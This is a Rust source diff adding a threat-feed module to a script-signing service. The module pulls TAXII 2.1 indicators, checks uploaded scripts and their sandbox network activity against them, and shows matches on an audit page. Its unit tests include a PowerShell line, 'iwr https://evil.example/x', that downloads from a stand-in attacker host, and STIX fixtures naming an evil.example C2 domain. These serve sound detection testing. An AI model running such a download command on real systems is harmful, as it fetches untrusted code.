@@ -1,0 +1,708 @@
+//! Threat feeds. Fetches indicators over TAXII 2.1 and checks scripts against them, both when they're
+//! uploaded and again when a feed changes. Everything a feed sends is untrusted.
+use crate::{
+    outcome::When,
+    web::{self, WebError},
+    AppState,
+};
+use askama::Template;
+use axum::{
+    extract::{Path, State},
+    http::{HeaderMap, StatusCode},
+    response::Html,
+};
+use brigalow_core::{
+    intake::{EventKind, Finding, Report, Severity},
+    intel::{self, Kind, Match, Observable, OnMatch},
+    rbac::Action,
+};
+use brigalow_store::{intel::Indicator, Store, Tenant};
+use serde::Deserialize;
+use serde_json::Value;
+use sha2::Digest;
+use std::{path::PathBuf, sync::Arc, time::Duration};
+use uuid::Uuid;
+use zeroize::Zeroizing;
+
+const TAXII: &str = "application/taxii+json;version=2.1";
+const PAGE: usize = 1000;
+const MAX_PAGES: usize = 2000;
+const MAX_BODY: usize = 64 * 1_048_576;
+
+#[derive(Clone, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct Config {
+    pub org: Uuid,
+    pub name: String,
+    /// The collection's own address, ending in /collections/<id>/.
+    pub url: String,
+    pub username: Option<String>,
+    /// The password, or a bearer token when there's no username. One or the other, never in here.
+    pub secret_file: Option<PathBuf>,
+    pub secret_env: Option<String>,
+    pub tls_ca_file: Option<PathBuf>,
+    #[serde(default = "hourly")]
+    pub every_minutes: u32,
+    #[serde(default)]
+    pub on_match: OnMatch,
+    /// Indicators the feed is less sure of than this (0 to 100) aren't used.
+    #[serde(default)]
+    pub min_confidence: u8,
+    /// Domains and addresses that never count, for when a feed lists something you rely on.
+    #[serde(default)]
+    pub ignore: Vec<String>,
+}
+fn hourly() -> u32 {
+    60
+}
+enum Auth {
+    None,
+    Basic(String, Zeroizing<String>),
+    Bearer(Zeroizing<String>),
+}
+pub struct Feed {
+    pub org: Uuid,
+    pub name: String,
+    pub host: String,
+    pub every_minutes: u32,
+    pub on_match: OnMatch,
+    min_confidence: u8,
+    ignore: Vec<String>,
+    objects: url::Url,
+    client: reqwest::Client,
+    auth: Auth,
+}
+pub fn build(configs: &[Config]) -> Result<Vec<Arc<Feed>>, &'static str> {
+    let mut seen = std::collections::BTreeSet::new();
+    configs
+        .iter()
+        .map(|c| {
+            let named = !c.name.trim().is_empty()
+                && c.name.chars().count() <= 80
+                && !c.name.chars().any(char::is_control);
+            if !named || !seen.insert((c.org, &c.name)) {
+                return Err("each threat feed needs its own name");
+            }
+            if !(5..=10_080).contains(&c.every_minutes) || c.min_confidence > 100 {
+                return Err("invalid threat feed timing or confidence");
+            }
+            let url = url::Url::parse(&c.url).map_err(|_| "invalid threat feed URL")?;
+            if url.scheme() != "https"
+                || url.host_str().is_none()
+                || !url.username().is_empty()
+                || url.password().is_some()
+                || url.query().is_some()
+                || url.fragment().is_some()
+                || !url.path().contains("/collections/")
+            {
+                return Err("a threat feed URL must be an HTTPS address of one collection, without a password");
+            }
+            let objects = format!("{}/objects/", url.as_str().trim_end_matches('/'));
+            let secret = match (&c.secret_file, &c.secret_env) {
+                (Some(_), Some(_)) => return Err("choose one secret source for each threat feed"),
+                (Some(path), None) => Some(
+                    crate::config::secret_file(path).map_err(|_| "cannot read threat feed secret")?,
+                ),
+                (None, Some(name)) => {
+                    Some(std::env::var(name).map_err(|_| "threat feed secret isn't set")?)
+                }
+                (None, None) => None,
+            }
+            .map(Zeroizing::new);
+            if secret
+                .as_ref()
+                .is_some_and(|s| s.is_empty() || s.chars().any(char::is_control))
+            {
+                return Err("invalid threat feed secret");
+            }
+            let auth = match (&c.username, secret) {
+                (Some(name), Some(secret)) => Auth::Basic(name.clone(), secret),
+                (None, Some(secret)) => Auth::Bearer(secret),
+                (None, None) => Auth::None,
+                (Some(_), None) => return Err("a threat feed username needs a password"),
+            };
+            let mut client = reqwest::Client::builder()
+                .https_only(true)
+                .no_proxy()
+                .redirect(reqwest::redirect::Policy::none())
+                .connect_timeout(Duration::from_secs(10))
+                .timeout(Duration::from_secs(120));
+            if let Some(path) = &c.tls_ca_file {
+                let bytes = std::fs::read(path).map_err(|_| "cannot read threat feed TLS CA")?;
+                client = client.add_root_certificate(
+                    reqwest::Certificate::from_pem(&bytes)
+                        .map_err(|_| "invalid threat feed TLS CA")?,
+                );
+            }
+            Ok(Arc::new(Feed {
+                org: c.org,
+                name: c.name.clone(),
+                host: url.host_str().unwrap_or_default().into(),
+                every_minutes: c.every_minutes,
+                on_match: c.on_match,
+                min_confidence: c.min_confidence,
+                ignore: c
+                    .ignore
+                    .iter()
+                    .map(|v| {
+                        intel::normalise(Kind::Domain, v)
+                            .or_else(|| intel::normalise(Kind::Ip, v))
+                            .ok_or("a threat feed can only ignore domains and addresses")
+                    })
+                    .collect::<Result<_, _>>()?,
+                objects: url::Url::parse(&objects).map_err(|_| "invalid threat feed URL")?,
+                client: client.build().map_err(|_| "cannot build threat feed client")?,
+                auth,
+            }))
+        })
+        .collect()
+}
+#[derive(Deserialize)]
+struct Envelope {
+    #[serde(default)]
+    more: bool,
+    next: Option<String>,
+    #[serde(default)]
+    objects: Vec<Value>,
+}
+/// What one page says: every indicator it mentions, the ones we can use, and how many we can't.
+#[derive(Default)]
+struct Page {
+    seen: Vec<String>,
+    keep: Vec<Indicator>,
+    unused: i64,
+}
+fn moment(value: &Value) -> Option<i64> {
+    let text = value.as_str()?;
+    time::OffsetDateTime::parse(text, &time::format_description::well_known::Rfc3339)
+        .ok()
+        .map(time::OffsetDateTime::unix_timestamp)
+}
+fn read(objects: &[Value], min_confidence: u8) -> Page {
+    let mut page = Page::default();
+    for object in objects {
+        let (Some("indicator"), Some(id)) = (object["type"].as_str(), object["id"].as_str()) else {
+            continue;
+        };
+        if id.is_empty() || id.len() > 200 || id.chars().any(char::is_control) {
+            continue;
+        }
+        page.seen.push(id.into());
+        if object["revoked"].as_bool() == Some(true) {
+            continue;
+        }
+        let sure = object["confidence"]
+            .as_u64()
+            .is_none_or(|c| c >= u64::from(min_confidence));
+        let stix = object["pattern_type"].as_str().is_none_or(|t| t == "stix");
+        let found = object["pattern"]
+            .as_str()
+            .filter(|_| stix && sure)
+            .map(intel::pattern)
+            .unwrap_or_default();
+        if found.is_empty() {
+            page.unused += 1;
+            continue;
+        }
+        let name = object["name"]
+            .as_str()
+            .and_then(|n| crate::people::clean(n, 120))
+            .unwrap_or_default();
+        // An indicator with thousands of values is a list. Keep it bounded all the same.
+        page.keep.extend(
+            found
+                .into_iter()
+                .take(10_000)
+                .map(|(kind, value)| Indicator {
+                    id: id.into(),
+                    kind,
+                    value,
+                    name: name.clone(),
+                    valid_from: moment(&object["valid_from"]),
+                    valid_until: moment(&object["valid_until"]),
+                }),
+        );
+    }
+    page
+}
+impl Feed {
+    async fn page(
+        &self,
+        added_after: Option<&str>,
+        next: Option<&str>,
+    ) -> Result<(Envelope, Option<String>), &'static str> {
+        let mut url = self.objects.clone();
+        {
+            let mut query = url.query_pairs_mut();
+            query.append_pair("match[type]", "indicator");
+            query.append_pair("limit", &PAGE.to_string());
+            if let Some(after) = added_after {
+                query.append_pair("added_after", after);
+            }
+            if let Some(next) = next {
+                query.append_pair("next", next);
+            }
+        }
+        let request = self.client.get(url).header("accept", TAXII);
+        let request = match &self.auth {
+            Auth::None => request,
+            Auth::Basic(name, secret) => request.basic_auth(name, Some(secret.as_str())),
+            Auth::Bearer(secret) => request.bearer_auth(secret.as_str()),
+        };
+        let mut response = request.send().await.map_err(|e| {
+            if e.is_timeout() {
+                "It took too long to answer."
+            } else if e.is_connect() {
+                "Brigalow couldn\u{2019}t connect. Check the address, and that its certificate is trusted."
+            } else {
+                "The connection failed."
+            }
+        })?;
+        match response.status().as_u16() {
+            200 => {}
+            401 | 403 => {
+                return Err("It didn\u{2019}t accept Brigalow\u{2019}s username or password.")
+            }
+            404 => return Err("There\u{2019}s no collection at that address."),
+            406 | 415 => return Err("It doesn\u{2019}t support TAXII 2.1."),
+            429 | 503 => return Err("It\u{2019}s too busy. Brigalow will try again."),
+            300..=399 => {
+                return Err("It redirected Brigalow somewhere else, which isn\u{2019}t allowed.")
+            }
+            _ => return Err("It answered with an error."),
+        }
+        let last = response
+            .headers()
+            .get("x-taxii-date-added-last")
+            .and_then(|v| v.to_str().ok())
+            .filter(|v| moment(&Value::from(*v)).is_some())
+            .map(Into::into);
+        let mut body = vec![];
+        while let Some(chunk) = response
+            .chunk()
+            .await
+            .map_err(|_| "The connection failed.")?
+        {
+            if body.len() + chunk.len() > MAX_BODY {
+                return Err("It sent more in one page than Brigalow accepts.");
+            }
+            body.extend_from_slice(&chunk);
+        }
+        let envelope = serde_json::from_slice(&body)
+            .map_err(|_| "It sent something that isn\u{2019}t a TAXII 2.1 answer.")?;
+        Ok((envelope, last))
+    }
+    /// Fetches everything new. Returns whether anything changed. If it stops partway, the next try
+    /// starts from the same place, and storing a page twice does no harm.
+    async fn fetch(&self, tenant: &Tenant) -> Result<bool, &'static str> {
+        const STORE: &str = "Brigalow couldn\u{2019}t save it.";
+        let from = tenant
+            .threat_feed(&self.name)
+            .await
+            .map_err(|_| STORE)?
+            .added_after;
+        let (mut next, mut latest, mut unused, mut changed) = (None::<String>, None, 0, false);
+        for _ in 0..MAX_PAGES {
+            let (envelope, last) = self.page(from.as_deref(), next.as_deref()).await?;
+            let min = self.min_confidence;
+            let (page, more, after) = tokio::task::spawn_blocking(move || {
+                (
+                    read(&envelope.objects, min),
+                    envelope.more,
+                    envelope.next.filter(|n| !n.is_empty() && n.len() <= 2000),
+                )
+            })
+            .await
+            .map_err(|_| STORE)?;
+            if !page.seen.is_empty() {
+                changed = true;
+                tenant
+                    .save_indicators(&self.name, &page.seen, &page.keep)
+                    .await
+                    .map_err(|_| STORE)?;
+            }
+            unused += page.unused;
+            latest = last.or(latest);
+            if !more {
+                break;
+            }
+            // Without somewhere to go next, the same page would come back for ever.
+            if after.is_none() || after == next {
+                return Err("It said there was more, but not where to find it.");
+            }
+            next = after;
+        }
+        tenant
+            .threat_feed_checked(&self.name, Ok((latest.as_deref(), unused)))
+            .await
+            .map_err(|_| STORE)?;
+        Ok(changed)
+    }
+    pub async fn refresh(&self, tenant: &Tenant) -> Result<bool, brigalow_store::Error> {
+        match self.fetch(tenant).await {
+            Ok(changed) => Ok(changed),
+            Err(problem) => {
+                tracing::warn!(feed = %self.name, problem, "threat feed failed; will retry");
+                tenant.threat_feed_checked(&self.name, Err(problem)).await?;
+                Ok(false)
+            }
+        }
+    }
+    pub(crate) fn ignores(&self, m: &Match) -> bool {
+        self.ignore.iter().any(|i| {
+            [&m.found, &m.listed]
+                .into_iter()
+                .any(|v| v == i || v.strip_suffix(i.as_str()).is_some_and(|v| v.ends_with('.')))
+                || url::Url::parse(&m.found)
+                    .ok()
+                    .and_then(|u| u.host_str().map(|h| h == i))
+                    .unwrap_or_default()
+        })
+    }
+}
+pub fn of(feeds: &[Arc<Feed>], org: Uuid) -> Vec<Arc<Feed>> {
+    feeds.iter().filter(|f| f.org == org).cloned().collect()
+}
+fn names(feeds: &[Arc<Feed>]) -> Vec<String> {
+    feeds.iter().map(|f| f.name.clone()).collect()
+}
+/// What a file is and mentions. Slow for a very large script, so never call it on an async thread.
+fn read_script(content: &[u8]) -> (Vec<Observable>, bool) {
+    let text = brigalow_crypto::authenticode::source(content).unwrap_or_default();
+    let (mut all, too_many) = intel::observables(&text);
+    let file = [
+        (Kind::Sha256, format!("{:x}", sha2::Sha256::digest(content))),
+        (Kind::Sha1, format!("{:x}", sha1::Sha1::digest(content))),
+        (Kind::Md5, format!("{:x}", md5::Md5::digest(content))),
+    ];
+    all.extend(file.map(|(kind, value)| Observable {
+        kind,
+        value,
+        line: None,
+    }));
+    (all, too_many)
+}
+/// Checks an upload against every feed. An error means it wasn't checked, so it mustn't be signed.
+pub(crate) async fn check(
+    feeds: &[Arc<Feed>],
+    tenant: &Tenant,
+    id: Uuid,
+    content: Vec<u8>,
+    report: &Report,
+) -> Result<Vec<Finding>, brigalow_store::Error> {
+    let (mut all, too_many) = tokio::task::spawn_blocking(move || read_script(&content))
+        .await
+        .map_err(|_| brigalow_store::Error::Invalid)?;
+    // Addresses the script really tried to reach, however it hid them in the code.
+    for event in &report.detonation.events {
+        if event.kind == EventKind::Network {
+            let address = event.detail.split(' ').next().unwrap_or_default();
+            if let Some(value) = intel::normalise(Kind::Ip, address) {
+                if !all.iter().any(|o| o.kind == Kind::Ip && o.value == value) {
+                    all.push(Observable {
+                        kind: Kind::Ip,
+                        value,
+                        line: None,
+                    });
+                }
+            }
+        }
+    }
+    tenant.save_observables(id, &all).await?;
+    if feeds.is_empty() {
+        return Ok(vec![]);
+    }
+    let mut findings = vec![];
+    let note = |severity, detail: String| Finding {
+        rule: "threat-list-status".into(),
+        severity,
+        detail,
+        line: None,
+    };
+    if too_many {
+        findings.push(note(
+            Severity::Medium,
+            "Mentions more addresses than Brigalow can check against threat lists".into(),
+        ));
+    }
+    for m in tenant.listed(&names(feeds), &all).await? {
+        if let Some(feed) = feeds.iter().find(|f| f.name == m.feed) {
+            if !feed.ignores(&m) && findings.len() < 50 {
+                findings.push(m.finding(feed.on_match));
+            }
+        }
+    }
+    for feed in feeds {
+        let state = tenant.threat_feed(&feed.name).await?;
+        if state.checked_at.is_none() {
+            findings.push(note(
+                Severity::Info,
+                format!(
+                    "The {} threat list hasn\u{2019}t loaded yet, so it wasn\u{2019}t used",
+                    feed.name
+                ),
+            ));
+        } else if state.failing_since.is_some() {
+            findings.push(note(
+                Severity::Info,
+                format!(
+                    "The {} threat list couldn\u{2019}t be updated, so an older copy was used",
+                    feed.name
+                ),
+            ));
+        }
+    }
+    Ok(findings)
+}
+/// Signed scripts a feed has listed since, that nobody has chosen to ignore.
+pub(crate) async fn late(
+    feeds: &[Arc<Feed>],
+    tenant: &Tenant,
+    intake: Option<Uuid>,
+) -> Result<Vec<brigalow_store::intel::LateMatch>, brigalow_store::Error> {
+    if feeds.is_empty() {
+        return Ok(vec![]);
+    }
+    let mut all = tenant.late_matches(intake).await?;
+    all.retain(|l| {
+        feeds
+            .iter()
+            .any(|f| f.name == l.found.feed && !f.ignores(&l.found))
+    });
+    Ok(all)
+}
+/// Runs until the server stops: refreshes each feed when it's due, then looks again at signed scripts.
+pub async fn run(store: Store, org: Uuid, feeds: Vec<Arc<Feed>>) {
+    let tenant = store.tenant(org);
+    loop {
+        if tick(&tenant, &feeds).await.is_err() {
+            tracing::warn!("threat feed upkeep failed; will retry");
+        }
+        tokio::time::sleep(Duration::from_secs(30)).await;
+    }
+}
+pub async fn tick(tenant: &Tenant, feeds: &[Arc<Feed>]) -> Result<(), brigalow_store::Error> {
+    // Scripts from before there were feeds, a few at a time.
+    for id in tenant.unread_scripts().await? {
+        if let Some((_, content)) = tenant.intake(id).await? {
+            let (all, _) = tokio::task::spawn_blocking(move || read_script(&content))
+                .await
+                .map_err(|_| brigalow_store::Error::Invalid)?;
+            tenant.save_observables(id, &all).await?;
+        }
+    }
+    for feed in feeds {
+        let state = tenant.threat_feed(&feed.name).await?;
+        let every = i64::from(feed.every_minutes) * 60;
+        // After a failure, try again within five minutes.
+        let wait = if state.failing_since.is_some() {
+            every.min(300)
+        } else {
+            every
+        };
+        let due = state
+            .tried_at
+            .is_none_or(|t| t + wait <= crate::auth::now());
+        if due {
+            feed.refresh(tenant).await?;
+        }
+    }
+    tenant.find_late_matches(&names(feeds)).await?;
+    Ok(())
+}
+
+pub(crate) struct FeedView {
+    pub name: String,
+    pub host: String,
+    pub every: String,
+    pub blocks: bool,
+    pub checked: Option<When>,
+    pub failing: Option<(When, String)>,
+    pub indicators: String,
+    pub unused: Option<String>,
+}
+pub(crate) struct LateView {
+    pub id: Uuid,
+    pub script: String,
+    pub found: String,
+    pub feed: String,
+    pub at: When,
+}
+#[derive(Template)]
+#[template(path = "threats.html")]
+pub(crate) struct ThreatsTemplate {
+    pub shell: web::Shell,
+    pub feeds: Vec<FeedView>,
+    pub late: Vec<LateView>,
+}
+pub(crate) fn how_often(minutes: u32) -> String {
+    match (minutes % 1440, minutes % 60) {
+        (0, _) if minutes == 1440 => "Every day".into(),
+        (0, _) => format!("Every {} days", minutes / 1440),
+        (_, 0) if minutes == 60 => "Every hour".into(),
+        (_, 0) => format!("Every {} hours", minutes / 60),
+        _ => format!("Every {minutes} minutes"),
+    }
+}
+fn thousands(number: i64) -> String {
+    let digits = number.to_string();
+    let mut out = String::new();
+    for (i, digit) in digits.chars().enumerate() {
+        if i > 0 && (digits.len() - i).is_multiple_of(3) {
+            out.push(',');
+        }
+        out.push(digit);
+    }
+    out
+}
+pub async fn page(
+    State(state): State<AppState>,
+    Path(org): Path<Uuid>,
+    headers: HeaderMap,
+) -> web::Result<Html<String>> {
+    let session = web::session(&state, &headers, org).await?;
+    if !session.principal.allows(Action::Audit) {
+        return Err(WebError(StatusCode::FORBIDDEN));
+    }
+    let tenant = state.store.tenant(org);
+    let configured = of(&state.portal.threats, org);
+    let mut feeds = vec![];
+    for feed in &configured {
+        let now = tenant.threat_feed(&feed.name).await?;
+        feeds.push(FeedView {
+            name: feed.name.clone(),
+            host: feed.host.clone(),
+            every: how_often(feed.every_minutes),
+            blocks: feed.on_match == OnMatch::Block,
+            checked: now.checked_at.map(When),
+            failing: now.failing_since.map(When).zip(now.problem),
+            indicators: thousands(now.indicators),
+            unused: (now.unused > 0).then(|| thousands(now.unused)),
+        });
+    }
+    let late = late(&configured, &tenant, None)
+        .await?
+        .into_iter()
+        .map(|l| LateView {
+            id: l.intake,
+            script: l.script,
+            found: if l.found.kind.is_file() {
+                "the whole file".into()
+            } else {
+                l.found.found
+            },
+            feed: l.found.feed,
+            at: When(l.found_at),
+        })
+        .collect();
+    ThreatsTemplate {
+        shell: web::Shell::load(&state, org, &session, "threats").await?,
+        feeds,
+        late,
+    }
+    .render()
+    .map(Html)
+    .map_err(|_| WebError(StatusCode::INTERNAL_SERVER_ERROR))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use serde_json::json;
+    fn config() -> Config {
+        Config {
+            org: Uuid::nil(),
+            name: "Example".into(),
+            url: "https://taxii.example/api/collections/1/".into(),
+            username: None,
+            secret_file: None,
+            secret_env: None,
+            tls_ca_file: None,
+            every_minutes: 60,
+            on_match: OnMatch::Block,
+            min_confidence: 0,
+            ignore: vec![],
+        }
+    }
+    #[test]
+    fn only_a_safe_address_is_accepted() {
+        assert!(build(&[config()]).is_ok());
+        for url in [
+            "http://taxii.example/api/collections/1/",
+            "https://user:pass@taxii.example/api/collections/1/",
+            "https://taxii.example/taxii2/",
+            "https://taxii.example/api/collections/1/?a=b",
+        ] {
+            let bad = Config {
+                url: url.into(),
+                ..config()
+            };
+            assert!(build(&[bad]).is_err(), "{url}");
+        }
+        let half = Config {
+            username: Some("agency".into()),
+            ..config()
+        };
+        assert!(build(&[half]).is_err());
+        assert!(build(&[config(), config()]).is_err());
+    }
+    #[test]
+    fn a_page_keeps_what_it_can_use_and_forgets_what_was_withdrawn() {
+        let page = read(
+            &[
+                json!({"type":"indicator","id":"indicator--1","pattern_type":"stix","pattern":"[domain-name:value = 'evil.example']","name":"Loader\u{202e} C2","valid_until":"2030-01-01T00:00:00Z","confidence":80}),
+                json!({"type":"indicator","id":"indicator--2","pattern":"[domain-name:value = 'old.example']","revoked":true}),
+                json!({"type":"indicator","id":"indicator--3","pattern_type":"yara","pattern":"rule x {}"}),
+                json!({"type":"indicator","id":"indicator--4","pattern":"[domain-name:value = 'maybe.example']","confidence":10}),
+                json!({"type":"malware","id":"malware--1","name":"x"}),
+                json!("nonsense"),
+            ],
+            50,
+        );
+        assert_eq!(page.seen.len(), 4);
+        assert_eq!((page.keep.len(), page.unused), (1, 2));
+        assert_eq!(page.keep[0].value, "evil.example");
+        assert!(!page.keep[0].name.contains('\u{202e}'));
+        assert_eq!(page.keep[0].valid_until, Some(1_893_456_000));
+    }
+    #[test]
+    fn a_name_you_rely_on_can_be_ignored() {
+        let feed = build(&[Config {
+            ignore: vec!["github.com".into()],
+            ..config()
+        }])
+        .unwrap();
+        let found = |found: &str| Match {
+            feed: "Example".into(),
+            indicator: "indicator--1".into(),
+            name: String::new(),
+            kind: Kind::Domain,
+            listed: found.into(),
+            found: found.into(),
+            line: None,
+        };
+        assert!(feed[0].ignores(&found("github.com")));
+        assert!(feed[0].ignores(&found("api.github.com")));
+        assert!(feed[0].ignores(&found("https://github.com/x")));
+        assert!(!feed[0].ignores(&found("notgithub.com")));
+    }
+    #[test]
+    fn numbers_and_times_read_naturally() {
+        assert_eq!(
+            (thousands(7), thousands(48_213)),
+            ("7".into(), "48,213".into())
+        );
+        assert_eq!(how_often(60), "Every hour");
+        assert_eq!(how_often(240), "Every 4 hours");
+        assert_eq!(how_often(15), "Every 15 minutes");
+        assert_eq!(how_often(1440), "Every day");
+    }
+    #[test]
+    fn a_script_is_known_by_all_three_fingerprints() {
+        let (all, _) = read_script(b"iwr https://evil.example/x");
+        let kinds: Vec<_> = all.iter().map(|o| o.kind).collect();
+        for kind in [Kind::Sha256, Kind::Sha1, Kind::Md5, Kind::Domain, Kind::Url] {
+            assert!(kinds.contains(&kind));
+        }
+    }
+}
